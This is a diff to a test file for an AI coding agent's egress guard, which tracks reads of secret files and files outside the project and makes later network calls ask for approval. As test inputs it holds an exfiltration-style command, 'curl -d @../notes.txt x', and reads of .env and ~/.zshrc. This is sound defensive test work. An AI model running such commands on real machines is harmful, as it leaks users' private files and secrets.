@@ -1,15 +1,23 @@
 import { mkdirSync, realpathSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
 import { join } from 'node:path';
-import { beforeEach, describe, expect, it, vi } from 'vitest';
+import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 import { z } from 'zod';
 import { approvalFor } from '../src/agent/approval';
-import { callTaint, EgressGuard, sendsOut, type TaintContext, userTaint } from '../src/agent/egress';
+import {
+  callReads,
+  callTaint,
+  EgressGuard,
+  outputTaint,
+  sendsOut,
+  type TaintContext,
+  userTaint,
+} from '../src/agent/egress';
 import { DEFAULTS } from '../src/config';
 import { mayReadFiles, mcpToolDefs, mcpToolName, readsFiles } from '../src/mcp/tools';
 // The built-in tools register their traits as their modules load; these tests call them by name only.
 import '../src/modes';
 import { inOneLook } from '../src/pathutil';
-import { commandNetworkReason, commandRunsCode } from '../src/tools/classify';
+import { classifyCommand, commandNetworkReason, commandRunsCode } from '../src/tools/classify';
 import { scratchRoot } from '../src/tools/output';
 import { builtinTool, defineTool, type Risk, type ToolDef, UNKNOWN_TRAITS } from '../src/tools/registry';
 import { realTempDir, stubHome, toolCtx } from './helpers';
@@ -37,6 +45,7 @@ beforeEach(() => {
   symlinkSync(join(home, 'Documents', 'private'), join(project, 'docs', 'private'));
   stubHome(home);
 });
+afterEach(() => vi.unstubAllEnvs());
 
 /** callTaint in the project, with the tool when it matters. */
 const taintOf = (name: string, args: Record<string, unknown>, o: Partial<TaintContext> = {}) =>
@@ -88,6 +97,31 @@ describe('callTaint: what a call read that should not leave the machine', () => 
     expect(taintOf('read_file', { path: '.env.example' })).toBeUndefined();
   });
 
+  it('not a file in a system temp folder, unless it is a secret or leads out of it', () => {
+    const temp = realTempDir('egress-temp');
+    writeFileSync(join(temp, 'nec.txt'), 'timetable\n');
+    writeFileSync(join(temp, '.env'), 'KEY=1\n');
+    symlinkSync(join(home, 'Documents'), join(temp, 'docs'));
+    symlinkSync(join(home, '.zshrc'), join(temp, 'rc'));
+    const reads = (path: string) => callReads('read_file', { path }, { cwd: project });
+    expect(reads(join(temp, 'nec.txt'))).toEqual({});
+    expect(taintOf('run_command', { command: `cd ${temp} && cat nec.txt` })).toBeUndefined();
+    expect(taintOf('run_command', { command: `grep -r stops ${temp}/nec.txt > out.txt` })).toBeUndefined();
+    expect(reads(join(temp, '.env')).secret).toMatch(/an environment file|a secret file/);
+    expect(reads(join(temp, 'rc')).secret).toMatch(/a secret file/);
+    expect(reads(join(temp, 'docs', 'private', 'diary.txt')).outside).toMatch(/a file outside the project/);
+    expect(reads(join(temp, 'docs', 'private', 'diary.txt')).secret).toBeUndefined();
+    // The tests' own home folder is in a temp folder, and one that holds a home folder holds its secrets.
+    stubHome('/Users/quail-test-nobody');
+    for (const path of ['/tmp', '/private/tmp', '/var/tmp', temp])
+      expect(taintOf('list_dir', { path }), path).toBeUndefined();
+  });
+
+  it('a home folder that TMPDIR names is not a temp folder', () => {
+    vi.stubEnv('TMPDIR', home);
+    expect(taintOf('read_file', { path: '~/notes.txt' })).toMatch(/outside the project/);
+  });
+
   it('a search of a folder outside the project, or of the home folder that holds secrets', () => {
     expect(taintOf('grep', { pattern: 'x', path: '~' })).toMatch(/^searched ~ \(/);
     expect(taintOf('list_dir', { path: '..' })).toMatch(/^listed/);
@@ -101,6 +135,7 @@ describe('callTaint: what a call read that should not leave the machine', () => 
   });
 
   it("only this session's scratch folder is exempt, not another session's", () => {
+    vi.stubEnv('QUAIL_DATA_DIR', join(home, '.local', 'share', 'quail')); // in the home folder, as it really is
     const mine = join(scratchRoot(), 'mine');
     const theirs = join(scratchRoot(), 'theirs');
     mkdirSync(mine, { recursive: true });
@@ -180,6 +215,40 @@ describe('callTaint for MCP tools', () => {
   });
 });
 
+describe('text that is too long to be a file name', () => {
+  /** A line of prose with no slash in it, which was read as one file's name. */
+  const prose = 'the stops are listed in the order the train calls at them '.repeat(6).trim();
+
+  it('is no secret file in what a command prints, before a colon', () => {
+    expect(outputTaint('run_command', `${prose}: 14 stops`, project)).toBeUndefined();
+    expect(outputTaint('grep', `docs/${prose}:3: stops`, project)).toBeUndefined();
+    expect(outputTaint('run_command', `${prose}: 14 stops\n.env:KEY=1`, project)).toMatch(
+      /\.env \(an environment file\)/,
+    );
+  });
+
+  it('is no secret file as a word of a command', () => {
+    for (const command of [
+      `git commit -m "${prose}/${prose}"`,
+      `python3 -c 'print("${prose}/x")'`,
+      `cat > notes.md <<'EOF'\n"${prose}/x"\nEOF`,
+    ]) {
+      expect(callReads('run_command', { command }, { cwd: project }), command).toEqual({});
+      expect(classifyCommand(command, project).danger, command).toBeUndefined();
+    }
+  });
+
+  it('still counts as one when the disk could hold it, or for any other reason quail can’t follow a path', () => {
+    const reads = (path: string) => callReads('read_file', { path }, { cwd: project }).secret;
+    symlinkSync('loop', join(project, 'loop'));
+    expect(reads('loop')).toMatch(/a path quail can't follow/);
+    expect(reads(`/.nofollow${home}/notes.txt`)).toMatch(/a path quail can't follow/);
+    expect(reads(`/.nofollow${home}/${'a'.repeat(255)}`)).toMatch(/a path quail can't follow/);
+    // The Mac's disk takes 200 of these for one name however they are written: é as one character, or as e and ´.
+    expect(reads(`/.nofollow${home}/${'e\u0301'.repeat(200)}`)).toMatch(/a path quail can't follow/);
+  });
+});
+
 describe('userTaint: what the user brought in', () => {
   it('an @-attached file outside the project, not one inside it', () => {
     const inside = 'look\n\n<attached_files>\n<file path="src/a.ts">\nx\n</file>\n</attached_files>';
@@ -190,7 +259,7 @@ describe('userTaint: what the user brought in', () => {
 
   it('an @-attached image outside the project, not one inside it', () => {
     expect(userTaint('what is in [image: shots/a.png]?', project)).toBeUndefined();
-    expect(userTaint('what is in [image: ../../elsewhere/a.png]?', project)).toMatch(/^had .*a\.png.* attached$/);
+    expect(userTaint('what is in [image: ../elsewhere/a.png]?', project)).toMatch(/^had .*a\.png.* attached$/);
   });
 
   it('a ! command that read a secret', () => {
@@ -332,6 +401,8 @@ function approval(
   args: Record<string, unknown>,
   o: {
     egress?: string;
+    /** The call itself read it, and it is an ordinary file outside the project. */
+    thisCall?: boolean;
     rules?: Partial<typeof rules>;
     offline?: boolean;
     auto?: boolean;
@@ -347,7 +418,7 @@ function approval(
     auto: o.auto ?? true,
     allowed: new Set(o.allowed ?? [t.name]),
     autoApproveNetwork: true,
-    egress: o.egress,
+    egress: o.egress === undefined ? undefined : { read: o.egress, thisCall: o.thisCall },
     egressOffline: o.offline,
   });
 }
@@ -361,6 +432,20 @@ describe('approvalFor after a taint', () => {
       ask: true,
       reason: 'this conversation read ~/.zshrc (a secret file), so network calls ask first',
     });
+  });
+
+  it('asks for the call that reads a file outside the project and can send it out, and says it is that one', () => {
+    const own = { egress: 'ran a command that reads ~/notes.txt (a file outside the project)', thisCall: true };
+    const reason =
+      'this call ran a command that reads ~/notes.txt (a file outside the project) and can send it out, so it asks first';
+    expect(approval(runCommandTool, { command: 'curl -d @../notes.txt x' }, own)).toEqual({ ask: true, reason });
+    for (const offline of [undefined, false])
+      expect(approval(runCommandTool, { command: 'node x.js ../notes.txt' }, { ...own, offline }).ask).toBe(true);
+    // It sends nothing, so nothing has to cut it off.
+    expect(approval(runCommandTool, { command: 'cp ../notes.txt .' }, { ...own, offline: false }).ask).toBe(false);
+    expect(approval(runCommandTool, { command: 'cp ../notes.txt .' }, { egress: taint, offline: false }).ask).toBe(
+      true,
+    );
   });
 
   it('asks even under an allow rule; a deny rule still denies', () => {
@@ -463,6 +548,28 @@ describe('EgressGuard', () => {
     expect(g2.taint).toBeUndefined();
   });
 
+  it('keeps an ordinary file outside the project apart from a secret, which comes first in what is saved', () => {
+    const outside = 'read ~/notes.txt (a file outside the project)';
+    const g = new EgressGuard();
+    g.scan([saved('read_file', { path: '~/notes.txt' })], project, noTools);
+    expect([g.taint, g.anyRead, g.toSave, g.toCopy]).toEqual([undefined, outside, outside, outside]);
+    g.scan([saved('read_file', { path: '~/.zshrc' })], project, noTools);
+    expect([g.taint, g.anyRead, g.toSave, g.toCopy]).toEqual([taint, taint, taint, taint]);
+    g.reset();
+    expect([g.taint, g.anyRead, g.toSave]).toEqual([undefined, undefined, '']);
+  });
+
+  it('saves output that is still being judged as a secret, also after an ordinary read', async () => {
+    const g = new EgressGuard();
+    g.note({ outside: 'read ~/notes.txt (a file outside the project)' });
+    let found = (_: string | undefined) => {};
+    const judged = g.noteLater(new Promise((done) => (found = done)));
+    expect(g.toSave).toMatch(/not checked for secrets/);
+    found(undefined);
+    await judged;
+    expect(g.toSave).toMatch(/notes\.txt/);
+  });
+
   it('sees a call made through call_tool in a loaded conversation', () => {
     const g = new EgressGuard();
     const wrapped = { name: 'read_file', arguments: { path: '~/.zshrc' } };
@@ -503,14 +610,14 @@ describe('EgressGuard', () => {
   });
 
   it("judges a loaded call under the name it was written with too: an MCP tool's can be another name for quail's", () => {
-    for (const [name, args] of [
-      ['open_file', { target: '~/notes.txt' }],
-      ['search_files', { query: 'key', root: '~/Documents' }],
-      ['call_tool', { name: 'search_files', arguments: { command: 'cat .env' } }],
+    for (const [name, args, isSecret] of [
+      ['open_file', { target: '~/notes.txt' }, false],
+      ['search_files', { query: 'key', root: '~/Documents' }, false],
+      ['call_tool', { name: 'search_files', arguments: { command: 'cat .env' } }, true],
     ] as const) {
       const g = new EgressGuard();
       g.scan([saved(name, args)], project, noTools);
-      expect(g.taint, `${name} ${JSON.stringify(args)}`).toBeDefined();
+      expect(isSecret ? g.taint : g.anyRead, `${name} ${JSON.stringify(args)}`).toBeDefined();
     }
     // No MCP tool can be called Write, and write_file shows the model nothing.
     const g = new EgressGuard();
